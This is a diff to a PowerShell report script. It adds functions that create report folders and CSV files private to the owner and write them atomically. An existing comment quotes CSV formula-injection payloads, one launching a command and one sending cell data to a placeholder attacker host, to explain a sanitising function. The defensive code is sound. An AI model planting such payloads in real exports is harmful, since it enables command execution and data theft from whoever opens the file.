@@ -247,6 +247,129 @@ function Get-ChangeNote {
     }
 }
 
+function New-ProtectedDirectory {
+    # Creates a report folder, and each missing parent, owner-only. The files inside are
+    # already private, but a folder New-Item creates takes the umask (0755 on most Linux
+    # hosts) or the parent's inherited ACL, so any local account could list it -- and the
+    # file names carry the customer label and say which file is the targeting list.
+    #
+    # Only levels this call creates are restricted. A folder that already exists was chosen
+    # by the operator (C:\Reports, a home directory) and changing its permissions would be
+    # a surprise this tool has no business springing. -SkipAclHardening, as everywhere,
+    # leaves permissions as the location gives them.
+    param(
+        [Parameter(Mandatory)][string]$Path,
+        [switch]$SkipAclHardening
+    )
+
+    $full = $ExecutionContext.SessionState.Path.GetUnresolvedProviderPathFromPSPath($Path)
+    $missing = [System.Collections.Generic.List[string]]::new()
+    $cursor = $full
+    while ($cursor -and -not (Test-Path -LiteralPath $cursor)) {
+        $missing.Insert(0, $cursor)
+        $cursor = Split-Path -Parent $cursor
+    }
+
+    foreach ($level in $missing) {
+        if (-not $IsWindows -and -not $SkipAclHardening) {
+            # 0700 at creation, so there is no moment the folder is listable. The umask can
+            # only narrow it further.
+            [void][System.IO.Directory]::CreateDirectory($level, [System.IO.UnixFileMode]448)
+        }
+        else {
+            New-Item -ItemType Directory -Path $level -Force | Out-Null
+        }
+        if (-not $SkipAclHardening) { Protect-OutputFile -Path $level -Directory }
+    }
+}
+
+function Write-ProtectedFile {
+    # Every report file is written through here, so none is ever readable by another local
+    # account, and none is ever visible under its real name half-written.
+    #
+    # Two failures this closes. A file created by Export-Csv or Set-Content takes the umask
+    # (0644 on most Linux hosts, inherited ACLs on a Windows share), and used to be narrowed
+    # only after every row was already in it -- anyone who opened it in that window kept the
+    # handle and could read the lot. And a run stopped mid-write left a truncated CSV under
+    # the final name, which looks exactly like a complete one.
+    #
+    # So: create an empty temporary file beside the target, private from the moment it
+    # exists (0600 at creation where .NET can do that, then Protect-OutputFile), write into
+    # it, and rename it over the target only once the write has finished. A rename within
+    # one folder replaces the old file in one step and keeps the new file's permissions.
+    param(
+        [Parameter(Mandatory)][string]$TargetPath,
+        # Receives the temporary path and writes the content to it. Must not refer to
+        # $TargetPath: the caller's own variables are visible to it, this one is not its own.
+        [Parameter(Mandatory)][scriptblock]$Writer,
+        [switch]$SkipAclHardening
+    )
+
+    # Resolved to a full path first: the .NET calls below resolve a relative path against the
+    # process directory, which is not PowerShell's current location.
+    $target = $ExecutionContext.SessionState.Path.GetUnresolvedProviderPathFromPSPath($TargetPath)
+    if (Test-Path -LiteralPath $target -PathType Container) {
+        throw "Cannot write $target`: a folder already has that name."
+    }
+    $directory = Split-Path -Parent $target
+    New-ProtectedDirectory -Path $directory -SkipAclHardening:$SkipAclHardening
+    $temp = Join-Path $directory ('.{0}.{1}.partial' -f [System.IO.Path]::GetFileName($target), [guid]::NewGuid().ToString('n'))
+
+    # Created 0600 rather than narrowed afterwards where the runtime allows it (.NET 7, so
+    # PowerShell 7.3+). Resolved by name so this still parses on an older PowerShell.
+    $optionsType = 'System.IO.FileStreamOptions' -as [type]
+    $modeType = 'System.IO.UnixFileMode' -as [type]
+    if (-not $IsWindows -and -not $SkipAclHardening -and $optionsType -and $modeType -and $optionsType.GetProperty('UnixCreateMode')) {
+        $options = $optionsType::new()
+        $options.Mode = [System.IO.FileMode]::CreateNew
+        $options.Access = [System.IO.FileAccess]::Write
+        $options.UnixCreateMode = [Enum]::ToObject($modeType, 384)
+        [System.IO.FileStream]::new($temp, $options).Dispose()
+    }
+    else {
+        [System.IO.File]::Open($temp, [System.IO.FileMode]::CreateNew, [System.IO.FileAccess]::Write).Dispose()
+    }
+
+    try {
+        # Narrowed while still empty, and checked: nothing is written until the file is
+        # verifiably private. Protect-OutputFile only warns when a filesystem refuses a
+        # permission change, which is right for a finished file but not here, where it would
+        # mean writing the report into a file anyone can read. Writing into an existing file
+        # keeps its permissions, and so does the rename below.
+        if (-not $SkipAclHardening) {
+            Protect-OutputFile -Path $temp
+            $private = $false
+            try {
+                if ($IsWindows) {
+                    $acl = Get-Acl -LiteralPath $temp
+                    $allowed = @(
+                        [System.Security.Principal.WindowsIdentity]::GetCurrent().User.Value
+                        'S-1-5-32-544'
+                    )
+                    $rules = @($acl.GetAccessRules($true, $true, [System.Security.Principal.SecurityIdentifier]))
+                    $private = $acl.AreAccessRulesProtected -and $rules.Count -gt 0 -and
+                        @($rules | Where-Object { $_.IdentityReference.Value -notin $allowed }).Count -eq 0
+                }
+                elseif ($modeType) {
+                    $private = [int]([System.IO.FileInfo]::new($temp).UnixFileMode) -eq 384
+                }
+            }
+            catch { $private = $false }
+            if (-not $private) {
+                throw "Could not restrict $TargetPath to this account, so nothing was written to it. Write to a filesystem that supports permissions, run on PowerShell 7.3 or later on Linux and macOS, or pass -SkipAclHardening to accept the default permissions knowingly."
+            }
+        }
+        & $Writer $temp
+        # File.Move rather than Move-Item: Move-Item puts the file INSIDE a folder of that
+        # name instead of failing, and overwrite:$true is a single rename on the same volume.
+        [System.IO.File]::Move($temp, $target, $true)
+    }
+    catch {
+        Remove-Item -LiteralPath $temp -Force -ErrorAction SilentlyContinue
+        throw
+    }
+}
+
 function Protect-CsvInjection {
     # CSV/formula injection. A display name of "=cmd|'/c calc'!A1" or
     # "=HYPERLINK(""http://attacker/""&A1,""Click"")" executes when the report is opened in
@@ -461,13 +584,12 @@ $allChanges = @($changes | Sort-Object `
 
 $exportChanges = if ($IncludeUnchanged) { $allChanges } else { @($allChanges | Where-Object Movement -ne 'Unchanged') }
 
-$outputDirectory = Split-Path -Parent $OutputPath
-if ($outputDirectory -and -not (Test-Path -LiteralPath $outputDirectory)) {
-    New-Item -ItemType Directory -Path $outputDirectory -Force | Out-Null
+# Restricted before it is written and renamed into place whole, with any missing folder
+# created private: the diff names users who are still stranded, which is a targeting list.
+Write-ProtectedFile -TargetPath $OutputPath -SkipAclHardening:$SkipAclHardening -Writer {
+    param($Destination)
+    $exportChanges | Protect-CsvInjection | Export-Csv -LiteralPath $Destination -NoTypeInformation -Encoding utf8BOM
 }
-
-$exportChanges | Protect-CsvInjection | Export-Csv -LiteralPath $OutputPath -NoTypeInformation -Encoding utf8BOM
-if (-not $SkipAclHardening) { Protect-OutputFile -Path $OutputPath }
 
 function Measure-Movement {
     param([string]$Movement)
